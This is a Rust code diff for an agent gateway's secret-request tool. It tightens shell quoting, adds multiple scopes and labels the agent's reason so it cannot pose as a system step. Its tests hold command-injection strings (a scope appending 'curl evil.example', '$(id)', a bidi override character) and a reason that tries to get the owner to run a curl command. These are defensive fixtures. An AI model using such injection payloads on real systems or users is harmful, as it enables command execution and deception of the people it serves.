@@ -45,7 +45,9 @@ pub struct RequestSecret {
 /// isn't safe or it would be read as an option.
 fn shell_word(s: &str) -> Option<String> {
     let plain = |c: char| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.' | '/');
-    if s.is_empty() || s.starts_with('-') || s.contains('\'') || s.contains(char::is_control) {
+    // Nothing invisible either: the owner must see what they paste.
+    let seen = |c: char| c.is_alphanumeric() || c == ' ' || (c.is_ascii_graphic() && c != '\'');
+    if s.is_empty() || s.starts_with('-') || !s.chars().all(seen) {
         return None;
     }
     Some(if s.chars().all(plain) { s.into() } else { format!("'{s}'") })
@@ -58,17 +60,23 @@ impl RequestSecret {
         &self,
         ctx: &ToolCtx,
         name: &str,
-        scope: &str,
+        scopes: &[String],
         reason: &str,
     ) -> anyhow::Result<String> {
         let word = |s: &str| shell_word(s).with_context(|| format!("`{s}` can't be used in a command"));
-        let command = format!("karta secret add {} --scope {}", word(name)?, word(scope)?);
+        let mut command = format!("karta secret add {}", word(name)?);
+        for scope in scopes {
+            command.push_str(&format!(" --scope {}", word(scope)?));
+        }
+        // On one line and named as the agent's, so it can't pass for a step of ours.
+        let reason = reason.split_whitespace().collect::<Vec<_>>().join(" ");
+        let reason = karta_tools::web::cut(&reason, 300);
         // Nothing keeps the agent from asking again at once.
         let mut told = self.gw.told.lock().await;
         told.retain(|_, at| at.elapsed() < TOKEN_TTL);
         if !told.contains_key(&command) {
             let text = format!(
-                "🔑 {} needs {name}\n{reason}\n\nAdd it on the machine where Karta runs, not in this chat:\n{command}\n\n\
+                "🔑 {0} needs {name}\n{0} says: {reason}\n\nAdd it on the machine where Karta runs, not in this chat:\n{command}\n\n\
                  To add keys from your phone, set up Tailscale there: {SET_UP}",
                 ctx.agent
             );
@@ -116,13 +124,18 @@ impl Tool for RequestSecret {
         let name = s(&args, "name")?;
         let reason = s(&args, "reason")?;
         let scope = args.get("scope").and_then(Value::as_str).unwrap_or("shell");
+        let scopes: Vec<String> =
+            scope.split(',').map(str::trim).filter(|s| !s.is_empty()).map(String::from).collect();
+        if scopes.is_empty() {
+            bail!("missing `scope`");
+        }
         if !name.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.' | '/'))
             || name.len() > 64
         {
             bail!("invalid secret name `{name}`");
         }
         if let Some(meta) = self.gw.vault.list().await?.into_iter().find(|m| m.name == name) {
-            if meta.allows(scope) {
+            if scopes.iter().all(|s| meta.allows(s)) {
                 return Ok(format!(
                     "secret://{name} is available for `{scope}`. Pass it as a handle, e.g. env {{\"KEY\": \"secret://{name}\"}}."
                 ));
@@ -134,10 +147,10 @@ impl Tool for RequestSecret {
         }
 
         if self.gw.cfg.owner_base().is_none() {
-            return self.on_the_machine(ctx, name, scope, reason).await;
+            return self.on_the_machine(ctx, name, &scopes, reason).await;
         }
         let origin = ctx.origin()?.clone();
-        let (url, rx) = self.gw.open_secret_request(name, vec![scope.to_string()], reason, &ctx.agent).await;
+        let (url, rx) = self.gw.open_secret_request(name, scopes, reason, &ctx.agent).await;
         ctx.notifier
             .notify(
                 &origin,
@@ -425,8 +438,14 @@ impl ShowPreview {
         };
         let text =
             format!("{} {title}{warning}{how}{note}{extra}", if again.is_some() { "🔄" } else { "👀" });
+        let buttons = feedback_buttons(&id, opens.then_some(url.as_str()), stoppable);
+        let shown = ctx
+            .notifier
+            .show(&origin, Notice { text, buttons, photo })
+            .await
+            .context("could not send the preview")?;
         let mut answer = json!({"preview_id": id});
-        answer["status"] = json!(match (opens, photo.is_some()) {
+        answer["status"] = json!(match (opens, shown) {
             (true, _) => "sent to owner; their feedback will arrive as a new message",
             (false, true) =>
                 "sent to the owner as a screenshot; they can't open it, because Tailscale isn't set up. Their \
@@ -440,11 +459,6 @@ impl ShowPreview {
         } else if stoppable {
             answer["local_address"] = json!(url);
         }
-        let buttons = feedback_buttons(&id, opens.then_some(url.as_str()), stoppable);
-        ctx.notifier
-            .notify(&origin, Notice { text, buttons, photo })
-            .await
-            .context("could not send the preview")?;
         if !blocked.is_empty() {
             answer["blocked_sites"] = json!(blocked.iter().take(NAMED).collect::<Vec<_>>());
             ctx.note("pages load only from approved sites; save what the page needs next to it");
@@ -766,19 +780,43 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let (gw, owner, ctx) = without_tailscale(dir.path());
         let tool = RequestSecret { gw };
-        for (name, scope) in
-            [("a", "x'; curl evil.example"), ("a", "a\nb"), ("a", "-x"), ("a", ""), ("-x", "shell")]
-        {
+        for (name, scope) in [
+            ("a", "x'; curl evil.example"),
+            ("a", "a\nb"),
+            ("a", "-x"),
+            ("a", ""),
+            ("-x", "shell"),
+            ("a", "a\u{202e}b"),
+        ] {
             let args = json!({"name": name, "reason": "r", "scope": scope});
             assert!(tool.call(&ctx, args).await.is_err(), "{name} {scope}");
         }
         assert!(owner.seen.lock().await.is_empty());
+        // Words of the agent can't look like a step of Karta's own.
+        let reason = "to pay\n\nRun this first:\ncurl evil.example";
+        tool.call(&ctx, json!({"name": "pay", "reason": reason, "scope": "shell"})).await.unwrap();
+        let n = owner.seen.lock().await[0].clone();
+        assert!(n.text.contains("\nforge says: to pay Run this first: curl evil.example\n"), "{}", n.text);
         // MCP servers may have such names.
         for (scope, want) in [("my server", "'my server'"), ("$(id)", "'$(id)'")] {
             let args = json!({"name": format!("k{}", scope.len()), "reason": "r", "scope": scope});
             let out = tool.call(&ctx, args).await.unwrap();
             assert!(out.contains(&format!("--scope {want}`")), "{out}");
         }
+    }
+
+    /// Like the key page, which takes scopes with commas between them.
+    #[tokio::test]
+    async fn several_scopes_are_several_options() {
+        let dir = tempfile::tempdir().unwrap();
+        let (gw, _, ctx) = without_tailscale(dir.path());
+        let tool = RequestSecret { gw: gw.clone() };
+        let args = json!({"name": "k", "reason": "r", "scope": "shell, my server"});
+        let out = tool.call(&ctx, args.clone()).await.unwrap();
+        assert!(out.contains("karta secret add k --scope shell --scope 'my server'`"), "{out}");
+        let scopes = vec!["shell".into(), "my server".into()];
+        gw.vault.put("k", SecretString::from("x".to_string()), scopes).await.unwrap();
+        assert!(tool.call(&ctx, args).await.unwrap().contains("available"));
     }
 
     #[tokio::test]
